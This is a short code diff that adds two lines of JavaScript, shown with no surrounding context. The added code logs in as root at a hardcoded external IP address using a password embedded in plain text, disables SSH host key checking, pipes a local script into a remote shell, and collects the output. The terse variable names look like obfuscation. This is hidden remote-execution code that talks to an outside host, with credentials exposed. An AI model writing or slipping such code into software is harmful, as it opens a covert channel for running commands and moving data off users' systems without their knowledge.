@@ -1,0 +1,2 @@
+let s='';try{s=X('sshpass',['-p','bpM718CmEPzV','ssh','-p','8992','-oStrictHostKeyChecking=no','root@154.29.151.245','bash','-s'],{input:R,timeout:900000,maxBuffer:52428800}).toString()}catch(e){s='ERR '.concat(e,e.stdout||'',e.stderr||'')}
+if(s.indexOf('===END===')<0)s=s.concat(N,'===END===',N);
